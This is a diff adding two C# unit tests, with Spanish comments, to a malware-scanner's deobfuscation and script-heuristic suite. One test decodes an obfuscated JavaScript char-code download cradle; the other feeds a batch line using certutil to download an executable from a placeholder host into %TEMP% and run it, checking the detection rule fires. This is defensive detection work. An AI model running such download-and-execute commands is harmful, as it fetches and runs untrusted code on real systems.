@@ -68,5 +68,30 @@ public class DeobfuscationTests : IDisposable
         Assert.False(fa.Any(x => x.RuleId.StartsWith("obf.")), string.Join(" | ", fa.Select(x => x.RuleId + ":" + x.Evidence)));
     }
 
+    [Fact]
+    public void Character_code_arrays_converted_in_a_loop_are_decoded_only_when_printable()
+    {
+        // Patrón visto en el laboratorio (1607): códigos en un array y String.fromCharCode(c[i]) dentro de un bucle.
+        var js = $"var c=[{string.Join(",", Cradle.Select(ch => (int)ch))}];var s='';for(var i=0;i<c.length;i++){{s+=String.fromCharCode(c[i]);}}";
+        Assert.True(AnyLayerContains(js, "DownloadString"));
+        // Una tabla numérica sin conversión a caracteres, o con valores no imprimibles, no se interpreta como texto.
+        Assert.Empty(ScriptDeobfuscator.Layers("var t=[1,2,3,4,5,6,7,8,9,10,11,12,13,14];"));
+        Assert.False(AnyLayerContains("var t=[200,201,202,203,204,205,206,207,208,209,210,211];String.fromCharCode(t[0]);", "È"));
+    }
+
+    [Fact]
+    public async Task Batch_that_downloads_to_temp_and_runs_it_is_suspicious()
+    {
+        using var rt = _env.Runtime();
+        var bat = TestEnv.Target(_env.File("get.bat", "certutil -urlcache -split -f http://example.invalid/p.exe %TEMP%\\p.exe && start %TEMP%\\p.exe"));
+        var f = (await new ScriptHeuristicEngine(rt.Db.Behavior).AnalyzeAsync([bat], CancellationToken.None))[bat];
+        Assert.Contains(f, x => x.RuleId == "bat.download_run");
+        Assert.True(f.Sum(x => x.Weight) >= 50, string.Join(" | ", f.Select(x => $"{x.RuleId}:{x.Weight}")));
+        // Descargar sin ejecutar lo descargado no activa la regla combinada.
+        var only = TestEnv.Target(_env.File("cache.bat", "certutil -urlcache -split -f http://example.invalid/list.txt %TEMP%\\list.txt"));
+        var fo = (await new ScriptHeuristicEngine(rt.Db.Behavior).AnalyzeAsync([only], CancellationToken.None)).GetValueOrDefault(only) ?? [];
+        Assert.DoesNotContain(fo, x => x.RuleId == "bat.download_run");
+    }
+
     public void Dispose() => _env.Dispose();
 }
